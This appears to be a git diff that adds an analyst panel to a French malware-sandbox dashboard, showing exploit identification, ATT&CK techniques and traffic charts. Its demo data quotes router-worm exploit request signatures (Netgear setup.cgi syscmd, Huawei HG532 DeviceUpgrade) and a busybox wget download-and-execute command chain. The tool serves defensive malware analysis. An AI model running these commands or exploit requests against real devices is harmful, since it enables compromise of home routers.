@@ -91,6 +91,27 @@
   .actions{display:flex;flex-wrap:wrap;gap:8px}
   .vide{color:var(--faible);font-style:italic;padding:6px 0}
   .note{color:var(--faible);font-size:.78rem;margin:0}
+  /* couche analyste (0.8.0) : impact lisible d'un coup d'œil */
+  .impact{border:1px solid rgba(255,77,94,.45);border-radius:14px;padding:12px 14px;background:linear-gradient(135deg,rgba(255,77,94,.16),rgba(167,139,250,.10) 55%,rgba(10,22,46,.7));display:grid;gap:10px;min-width:0}
+  .impact-haut{display:grid;gap:12px;grid-template-columns:minmax(0,1fr)}
+  @container a (min-width:900px){.impact-haut{grid-template-columns:150px minmax(0,1fr)}}
+  .jauge{display:block;width:150px;height:92px;margin:0 auto}
+  .verdict{font-size:1.25rem;font-weight:800;line-height:1.3;overflow-wrap:anywhere}
+  .verdict-s{color:var(--doux);font-size:.78rem}
+  .kpis{display:grid;gap:8px;grid-template-columns:repeat(3,minmax(0,1fr))}
+  @container a (min-width:1100px){.kpis{grid-template-columns:repeat(6,minmax(0,1fr))}}
+  .kpi{border:1px solid var(--trait);border-radius:10px;padding:6px 8px;background:rgba(6,13,27,.55);min-width:0}
+  .kpi .l{color:var(--doux);font-size:.72rem} .kpi .v{font-size:1.25rem;font-weight:800}
+  .kpi.chaud .v{color:var(--rouge)} .kpi.tiede .v{color:var(--orange)}
+  .chrono{display:block;width:100%;height:64px}
+  .tab{width:100%;border-collapse:collapse;font-size:.82rem} .tab th{text-align:left;color:var(--doux);font-weight:600;padding:4px 6px;border-bottom:1px solid var(--trait)}
+  .tab td{padding:6px;border-bottom:1px solid rgba(86,150,255,.1);vertical-align:top} .tab td:first-child{font-size:1.2rem;width:1.8em}
+  .tab .nom{font-weight:700} .tab .sous{color:var(--faible);font-size:.74rem}
+  .puce{display:inline-block;border-radius:999px;padding:1px 8px;margin:2px 3px 0 0;font-size:.72rem;border:1px solid rgba(41,182,246,.5);color:var(--cyan);text-decoration:none}
+  .puce.kev{border-color:rgba(255,77,94,.7);color:var(--rouge);font-weight:700} .puce.conf{border-color:rgba(255,159,28,.5);color:var(--orange)}
+  .techs{display:flex;flex-wrap:wrap;gap:6px} .techs details{border:1px solid rgba(167,139,250,.45);border-radius:10px;background:rgba(167,139,250,.08);padding:4px 8px;min-width:0;max-width:100%}
+  .techs summary{cursor:pointer;font-size:.8rem;color:#d9ccff} .techs summary b{color:var(--violet)} .techs ul{margin:6px 0 2px;padding-left:18px;font-size:.74rem;color:var(--doux)} .techs li{overflow-wrap:anywhere}
+  .cats{display:grid;gap:6px} .cats .t{display:flex;justify-content:space-between;gap:8px;font-size:.82rem} .cats .barre i{background:var(--violet)}
   @media (prefers-reduced-motion:reduce){*{transition:none!important;animation:none!important}}
 </style>
 <body>
@@ -155,6 +176,28 @@
         </div>
       </section>
 
+      <section class="impact" id="pImpact" hidden>
+        <div class="impact-haut">
+          <div><svg class="jauge" id="jauge" viewBox="0 0 150 92" role="img" data-i18n-attr="aria-label:banc.an.jauge" aria-label="Score d'agressivité"></svg></div>
+          <div><div class="verdict" id="verdict"></div><div class="verdict-s" id="verdictS"></div></div>
+        </div>
+        <div class="kpis" id="kpis"></div>
+        <div><div class="sous-t"><span data-i18n="banc.an.chrono">Activité réseau, seconde par seconde</span><span id="chronoInfo"></span></div><svg class="chrono" id="chrono" viewBox="0 0 600 64" preserveAspectRatio="none" aria-hidden="true"></svg></div>
+      </section>
+      <div class="grille paire" id="pAnalyste" hidden>
+        <section class="pan">
+          <h3><span data-i18n="banc.an.exploits">Exploits identifiés</span> <i id="exInfo"></i></h3>
+          <table class="tab"><thead><tr><th></th><th data-i18n="banc.an.col.exploit">Exploit · équipement</th><th data-i18n="banc.an.col.flux">Flux</th></tr></thead><tbody id="exploits"></tbody></table>
+          <div id="inconnues" class="barres"></div>
+        </section>
+        <section class="pan">
+          <h3><span data-i18n="banc.an.cats">Équipements visés</span> <i id="catInfo"></i></h3>
+          <div class="cats" id="cats"></div>
+          <h3><span data-i18n="banc.an.techs">Techniques MITRE ATT&amp;CK observées</span> <i id="techInfo"></i></h3>
+          <div class="techs" id="techs"></div>
+          <div class="pied" id="comport"></div>
+        </section>
+      </div>
       <div class="grille paire">
         <section class="pan">
           <h3><span data-i18n="banc.p.attaques">Attaques de la charge</span> <i id="aInfo"></i></h3>
@@ -273,6 +316,11 @@
     F.forEach(function(p){var b=h('button');b.type='button';b.setAttribute('aria-current',String(p.id===ETAT.sel));
       var is=issue(p),bd=h('div','badges');
       add(bd,h('span','b cyan',p.type==='session'?T("banc.type.session","session"):T("banc.type.echantillon","échantillon")),h('span','b'+(is[1]?' '+is[1]:''),is[0]));
+      var an=p.analyste;if(an){if(an.nature==='ver')bd.appendChild(h('span','b rouge',T("banc.i.ver","🦠 ver")));
+        if(an.categorie)bd.appendChild(h('span','b orange',catEmoji(an.categorie)+' '+catNom(an.categorie)));
+        if(an.kev)bd.appendChild(h('span','b rouge',T("banc.i.kev","⚠️ KEV {n}",{n:nb(an.kev)})));
+        if(an.cves)bd.appendChild(h('span','b',T("banc.i.cves","🧾 {n} CVE",{n:nb(an.cves)})));
+        if(typeof an.score==='number'&&an.score>0)bd.appendChild(h('span','b'+(an.score>=70?' rouge':an.score>=40?' orange':''),T("banc.i.score","score {n}",{n:an.score})));}
       if(p.echeance)bd.appendChild(h('span','b',T("banc.i.echeance","échéance")));
       if(p.envoye===false&&p.rapport)bd.appendChild(h('span','b',T("banc.i.non_envoye","rapport non envoyé")));
       add(b,add(h('div','l1'),h('span','mono',p.id),h('span',null,jour(p.debut)+' '+heure(p.debut))),h('div','l2',titrePassage(p)),bd);
@@ -343,6 +391,76 @@
       if(F.length>8)fi.appendChild(document.createTextNode(T("banc.f.plus"," · et {n} autres",{n:nb(F.length-8)})));}
     var is=el('issue');is.textContent=ETAT.sel&&!ETAT.direct&&a.id?T("banc.issue","Durée {d} s · {e} · sortie {s} · strace {st}",{d:nb(a.duree),e:a.erreur?T("banc.issue.erreur","erreur {x}",{x:a.erreur}):a.echeance?T("banc.issue.echeance","arrêté à l'échéance"):T("banc.issue.code","code {c}",{c:a.code_sortie==null?'—':a.code_sortie}),s:octets(a.sortie&&a.sortie.octets),st:octets(a.strace&&a.strace.octets)}):'';
     el('dZip').disabled=!(a.zip)||DEMO;el('dPcap').disabled=!a.pcap||!!ETAT.direct||DEMO;el('dAnalyse').disabled=!a.id||DEMO;
+    analyste();
+  }
+
+  // ---------- couche analyste (0.8.0) : impact, exploits, équipements, ATT&CK, chronologie ----------
+  var NS='http://www.w3.org/2000/svg';
+  function sv(tag,at){var e=document.createElementNS(NS,tag);for(var k in at)e.setAttribute(k,at[k]);return e;}
+  function catNom(c){return c==='routeur'?T("banc.cat.routeur","routeurs"):c==='caméra'?T("banc.cat.camera","caméras"):c==='passerelle FAI'?T("banc.cat.fai","passerelles FAI"):c==='NAS'?T("banc.cat.nas","NAS"):c==='IoT'?T("banc.cat.iot","objets connectés"):(c||T("banc.cat.autre","équipements"));}
+  function catEmoji(c){return {'routeur':'📡','caméra':'📹','passerelle FAI':'🌐','NAS':'🗄️','IoT':'🔌'}[c]||'🔧';}
+  function verdictTxt(v){if(!v)return '';var cat=catNom(v.categorie),n;
+    if(v.nature==='ver')n=v.categorie?T("banc.v.ver","🦠 ver de {cat}",{cat:cat}):T("banc.v.ver_seul","🦠 ver");
+    else if(v.nature==='exploitation')n=T("banc.v.exploitation","💥 exploitation de {cat}",{cat:cat});
+    else if(v.nature==='scanner')n=T("banc.v.scanner","🔭 balayage réseau");
+    else if(v.nature==='telechargeur')n=T("banc.v.telechargeur","📥 téléchargeur");
+    else if(v.nature==='bavard')n=T("banc.v.bavard","📶 charge qui parle au réseau");
+    else n=T("banc.v.muet","💤 aucune activité réseau mesurée");
+    var p=[];if(v.nature!=='muet'&&v.cibles_min)p.push(T("banc.v.cibles","{n} cibles/min",{n:nb(v.cibles_min)}));
+    if(v.exploits)p.push(T("banc.v.exploits","{n} exploit(s)",{n:nb(v.exploits)}));
+    if(v.categories)p.push(T("banc.v.categories","{n} type(s) d'équipements visés",{n:nb(v.categories)}));
+    if(v.kev)p.push(T("banc.v.kev","{n} CVE au catalogue KEV",{n:nb(v.kev)}));
+    return n+(p.length?' : '+p.join(', '):'');}
+  function couleurScore(s){return s>=70?'#ff4d5e':s>=40?'#ff9f1c':'#2ecc71';}
+  function jauge(score){var g=vide(el('jauge')),s=Math.max(0,Math.min(100,score||0)),a=Math.PI*(1-s/100);
+    g.appendChild(sv('path',{d:'M15 80 A60 60 0 0 1 135 80',fill:'none',stroke:'#24304f','stroke-width':12,'stroke-linecap':'round'}));
+    if(s>0)g.appendChild(sv('path',{d:'M15 80 A60 60 0 0 1 '+(75+60*Math.cos(a)).toFixed(1)+' '+(80-60*Math.sin(a)).toFixed(1),fill:'none',stroke:couleurScore(s),'stroke-width':12,'stroke-linecap':'round'}));
+    var t=sv('text',{x:75,y:72,'text-anchor':'middle','font-size':28,'font-weight':800,fill:couleurScore(s)});t.textContent=String(s);g.appendChild(t);
+    var u=sv('text',{x:75,y:90,'text-anchor':'middle','font-size':10,fill:'#9fb3d6'});u.textContent=T("banc.an.agressivite","agressivité /100");g.appendChild(u);}
+  function kpi(l,v,cls,def){var k=h('div','kpi'+(cls?' '+cls:''));k.title=def||'';add(k,h('div','l',l),h('div','v',v));return k;}
+  function chronoSvg(c){var g=vide(el('chrono'));el('chronoInfo').textContent='';if(!c)return;
+    var s=c.paquets||c.flux||[],q=c.contacts||null,m=0;s.forEach(function(v){if(v>m)m=v;});if(!s.length||!m)return;
+    var w=600/s.length,pts='0,64';s.forEach(function(v,i){pts+=' '+(i*w).toFixed(1)+','+(64-v/m*60).toFixed(1)+' '+((i+1)*w).toFixed(1)+','+(64-v/m*60).toFixed(1);});pts+=' 600,64';
+    g.appendChild(sv('polygon',{points:pts,fill:'rgba(255,77,94,.35)',stroke:'#ff4d5e','stroke-width':1}));
+    if(q){var mq=0;q.forEach(function(v){if(v>mq)mq=v;});if(mq){var l='';q.forEach(function(v,i){l+=(i?' ':'')+((i+.5)*w).toFixed(1)+','+(64-v/mq*60).toFixed(1);});g.appendChild(sv('polyline',{points:l,fill:'none',stroke:'#29b6f6','stroke-width':1.5}));}}
+    el('chronoInfo').textContent=(c.source==='pcap'?T("banc.an.chrono.pcap","{s} s · pic {p} paquets/s · bleu : cibles neuves/s",{s:nb(s.length),p:nb(m)}):T("banc.an.chrono.estimee","{s} s · pic {p} flux/s (estimé des groupes c2)",{s:nb(s.length),p:nb(m)}));}
+  function analyste(){
+    var a=(ETAT.analyse&&!ETAT.direct)?ETAT.analyse.analyse:null;el('pImpact').hidden=el('pAnalyste').hidden=!a;if(!a)return;
+    var m=a.mesures||{};el('verdict').textContent=verdictTxt(a.verdict_cles)||a.verdict||'';
+    el('verdictS').textContent=T("banc.an.verdict_s","Bâti sur les seules mesures du passage · base d'exploits {v}",{v:a.kb_version||'?'});
+    el('pImpact').title=a.score_formule||'';jauge(a.score);
+    var k=vide(el('kpis')),pi=typeof a.part_inconnue==='number'?Math.round(a.part_inconnue*100)+' %':'—';
+    add(k,kpi('🎯 '+T("banc.an.k.cibles","cibles/min"),nb(m.cibles_min),m.cibles_min>=600?'chaud':m.cibles_min>=60?'tiede':'',T("banc.an.k.cibles.def","Contacts distincts rapportés à la fenêtre d'activité mesurée.")),
+      kpi('💥 '+T("banc.an.k.exploits","exploits"),nb(m.familles),m.familles>=3?'chaud':m.familles?'tiede':''),
+      kpi('📡 '+T("banc.an.k.equipements","types d'équipements"),nb(m.categories),m.categories>=3?'chaud':''),
+      kpi('🧾 '+T("banc.an.k.cve","CVE"),nb(m.cves),m.cves?'tiede':''),
+      kpi('⚠️ '+T("banc.an.k.kev","KEV"),a.kev_connu?nb(m.kev):'—',m.kev?'chaud':'',a.kev_connu?T("banc.an.k.kev.def","CVE présentes dans la copie locale du catalogue KEV de la CISA."):T("banc.an.k.kev.absent","Catalogue KEV absent du banc : statut non évalué.")),
+      kpi('❓ '+T("banc.an.k.inconnu","flux non identifiés"),pi,a.part_inconnue>0.5?'tiede':''));
+    chronoSvg(a.chronologie);
+    var tb=vide(el('exploits')),E=a.exploits||[],mx=0;E.forEach(function(x){if(x.flux>mx)mx=x.flux;});
+    el('exInfo').textContent=T("banc.an.ex.info","{n} reconnus · {f} flux identifiés",{n:nb(E.length),f:nb(a.flux_identifies)});
+    E.forEach(function(x){var tr=h('tr'),c=h('td'),cv=h('div');
+      (x.cve||[]).forEach(function(id){var p=h('a','puce'+((x.kev||[]).indexOf(id)>=0?' kev':''),((x.kev||[]).indexOf(id)>=0?'⚠️ KEV ':'')+id);p.href='https://nvd.nist.gov/vuln/detail/'+encodeURIComponent(id);p.target='_blank';p.rel='noopener noreferrer';cv.appendChild(p);});
+      if(!(x.cve||[]).length)cv.appendChild(h('span','puce conf',T("banc.an.cve_a_confirmer","CVE à confirmer")));
+      (x.attck||[]).forEach(function(t){cv.appendChild(h('span','puce',t));});
+      add(c,h('div','nom',x.nom),h('div','sous',(x.vendeur||'')+' · '+(x.equipement||'')+' · '+(x.ports||[]).join(', ')+(x.confiance==='à confirmer'?' · '+T("banc.an.a_confirmer","identification à confirmer"):'')),cv);
+      c.title=(x.description||'')+'\n'+T("banc.an.source","Source : {s}",{s:x.source||'—'});
+      var b=h('div','barre'),i=h('i');i.style.width=(mx?Math.max(2,x.flux/mx*100):0)+'%';b.appendChild(i);
+      add(tr,h('td',null,x.emoji||'🔧'),c,add(h('td','mono',nb(x.flux)),b));tb.appendChild(tr);});
+    if(!E.length){var tr0=h('tr'),td0=h('td','vide',T("banc.an.ex.vide","Aucun exploit connu reconnu."));td0.colSpan=3;tr0.appendChild(td0);tb.appendChild(tr0);}
+    var inc=vide(el('inconnues'));
+    (a.inconnues||[]).slice(0,5).forEach(function(g){add(inc,add(h('div','barre-l'),add(h('div','t'),h('span','mono','❔ '+g.signature),h('span','mono',g.proto+'/'+g.port+' · '+nb(g.flux)))));});
+    if(a.inconnues_total)inc.appendChild(h('div','note',T("banc.an.inconnues","{n} signature(s) inconnue(s) — à identifier, jamais devinées",{n:nb(a.inconnues_total)})));
+    var ca=vide(el('cats')),C=a.categories||[],mc=0;C.forEach(function(x){if(x.flux>mc)mc=x.flux;});
+    el('catInfo').textContent=T("banc.an.cats.info","{n} type(s)",{n:nb(C.length)});
+    C.forEach(function(x){var b=h('div','barre'),i=h('i');i.style.width=(mc?Math.max(2,x.flux/mc*100):0)+'%';b.appendChild(i);
+      add(ca,add(h('div','barre-l'),add(h('div','t'),h('span',null,catEmoji(x.categorie)+' '+catNom(x.categorie)),h('span','mono',T("banc.an.cats.ligne","{e} exploit(s) · {f} flux",{e:nb(x.exploits),f:nb(x.flux)}))),b));});
+    if(!C.length)ca.appendChild(h('div','vide',T("banc.an.cats.vide","Aucun équipement visé identifié.")));
+    var te=vide(el('techs')),TE=a.techniques||[];el('techInfo').textContent=T("banc.an.techs.info","{n} prouvée(s)",{n:nb(TE.length)});
+    TE.forEach(function(t){var d=h('details'),s=h('summary'),lk=h('a',null,t.id);lk.href=/^https:\/\/attack\.mitre\.org\/techniques\/T\d{4}\/(\d{3}\/)?$/.test(t.url||'')?t.url:'#';lk.target='_blank';lk.rel='noopener noreferrer';
+      add(s,h('b',null,'🎯 '),lk,document.createTextNode(' '+t.nom+' · '+(t.preuves||[]).length));var ul=h('ul');(t.preuves||[]).forEach(function(p){ul.appendChild(h('li','mono',p));});add(d,s,ul);te.appendChild(d);});
+    if(!TE.length)te.appendChild(h('div','vide',T("banc.an.techs.vide","Aucune technique prouvée par les mesures.")));
+    var co=vide(el('comport'));(a.comportements||[]).forEach(function(x){var t=x.cle==='ecoute'?T("banc.an.co.ecoute","👂 écoute ouverte : ports {p}",{p:(x.ports||[]).join(', ')}):x.cle==='demon'?T("banc.an.co.demon","👻 se détache en démon (setsid)"):x.cle==='fork'?T("banc.an.co.fork","🔀 crée des processus (fork/clone)"):x.cle==='watchdog'?T("banc.an.co.watchdog","🐕 ouvre /dev/watchdog (empêche le redémarrage)"):x.cle==='upnp'?T("banc.an.co.upnp","🔦 découverte UPnP (M-SEARCH)"):x.texte;co.appendChild(h('div',null,t));});
   }
 
   // ---------- sélection, direct ----------
@@ -405,10 +523,25 @@
     c2_groupes:[{proto:'tcp',port:8080,signature:'GET /setup.cgi?next_file=netgear.cfg&todo=syscmd',flux:210,octets:52000,destinations:180},{proto:'tcp',port:49152,signature:'POST /soap.cgi?service=WANIPConn1',flux:205,octets:61000,destinations:170},{proto:'tcp',port:37215,signature:'POST /ctrlt/DeviceUpgrade_1',flux:190,octets:70000,destinations:160}],
     contacts_groupes:[{proto:'tcp',port:80,destinations:698,paquets:1400},{proto:'tcp',port:8080,destinations:573,paquets:1100},{proto:'tcp',port:49152,destinations:206,paquets:400},{proto:'tcp',port:37215,destinations:190,paquets:380},{proto:'tcp',port:5555,destinations:180,paquets:360}],
     fichiers:[{chemin:'/tmp/.ips',taille:0}],
+    analyse:{format:'secubox-sas-banc/analyse/1',kb_version:'2026-12-08.1',score:100,kev_connu:false,flux_identifies:1700,part_inconnue:0.08,inconnues_total:2,
+      inconnues:[{proto:'tcp',port:8443,signature:'GET /HNAP1/',flux:90}],
+      verdict:'🦠 ver de routeurs : 1 725 cibles/min, 3 exploits, 1 type d\'équipements visés',
+      verdict_cles:{nature:'ver',categorie:'routeur',cibles_min:1725,exploits:3,categories:1,kev:null},
+      mesures:{cibles_min:1725,contacts_total:2587,ports_distincts:9,familles:3,categories:1,cves:1,kev:null},
+      exploits:[{id:'netgear-setup-cgi',nom:'Netgear DGN — exécution de commande setup.cgi (todo=syscmd)',cve:[],kev:[],vendeur:'Netgear',equipement:'modem-routeur DGN',categorie:'routeur',emoji:'📡',attck:['T1190'],confiance:'à confirmer',flux:210,ports:[8080]},
+        {id:'upnp-soap-wanipconn',nom:'UPnP SOAP soap.cgi (WANIPConn1) — injection de commande',cve:[],kev:[],vendeur:'à confirmer',equipement:'routeur UPnP',categorie:'routeur',emoji:'📡',attck:['T1190'],confiance:'à confirmer',flux:205,ports:[49152]},
+        {id:'huawei-hg532-deviceupgrade',nom:'Huawei HG532 — injection de commande UPnP (DeviceUpgrade)',cve:['CVE-2017-17215'],kev:[],vendeur:'Huawei',equipement:'routeur HG532',categorie:'routeur',emoji:'📡',attck:['T1190'],confiance:'documentée',flux:190,ports:[37215]}],
+      categories:[{categorie:'routeur',exploits:3,flux:605}],
+      techniques:[{id:'T1190',nom:'Exploit Public-Facing Application',url:'https://attack.mitre.org/techniques/T1190/',preuves:['210 flux tcp/8080 : GET /setup.cgi?next_file=netgear.cfg&todo=syscmd']},
+        {id:'T1210',nom:'Exploitation of Remote Services',url:'https://attack.mitre.org/techniques/T1210/',preuves:['3 exploits envoyés à 510 destinations distinctes']},
+        {id:'T1595',nom:'Active Scanning',url:'https://attack.mitre.org/techniques/T1595/',preuves:['2587 contacts distincts']},
+        {id:'T1105',nom:'Ingress Tool Transfer',url:'https://attack.mitre.org/techniques/T1105/',preuves:['commande : /bin/busybox wget http://<ip>/i']}],
+      comportements:[{cle:'ecoute',ports:[33445]},{cle:'demon'},{cle:'upnp'}],
+      chronologie:{source:'pcap',paquets:[3,40,80,95,120,110,130,125,140,150,135,128,145,160,150,140],contacts:[2,20,30,28,35,30,33,31,36,40,34,30,35,38,36,33]}},
     scenario:{etapes:[{n:1,commande:'cd /tmp',code:0,jouee:true,sortie:'',strace_lignes:4},{n:2,commande:'/bin/busybox wget http://<ip>/i',code:0,jouee:true,sortie:"Connecting to <ip> (<ip>:80)\n",strace_lignes:120},{n:3,commande:'chmod 777 i; ./i telnet.arm',code:0,jouee:true,sortie:'[demon] bind <ip>:33445\n',strace_lignes:900}]}}};
   function demo(){var t=Date.now();ETAT.liste=[];for(var i=0;i<14;i++){var d=new Date(t-i*2400000).toISOString();
       ETAT.liste.push({id:'2026120811'+String(59-i).padStart(2,'0')+'09-'+(i?('a1b2c3'+String(10+i)).slice(0,8):'6876f816'),debut:d,fin:d,type:i%3?'session':'echantillon',arch:'arm',decor:i%3?'arm7':null,etapes:i%3?3:null,
-        sha256:'12013662abcdef',contacts_total:i===0?2587:(i%4===0?3:0),c2_total:i===0?1852:0,echeance:true,erreur:i===5?'preuve_isolement':null,rapport:true,envoye:true});}
+        sha256:'12013662abcdef',analyste:i===0?{nature:'ver',categorie:'routeur',score:100,cves:1,kev:null}:null,contacts_total:i===0?2587:(i%4===0?3:0),c2_total:i===0?1852:0,echeance:true,erreur:i===5?'preuve_isolement':null,rapport:true,envoye:true});}
     ETAT.liste[0].id='20261208110009-6876f816';ETAT.liste[0].type='session';ETAT.liste[0].decor='arm7';ETAT.liste[0].etapes=3;
     el('bDemo').hidden=false;el('pEtat').textContent=T("banc.etat.repos","Banc au repos");el('pEtat').className='pas p-vert';tuiles();liste();choisir(ETAT.liste[0].id);}
 
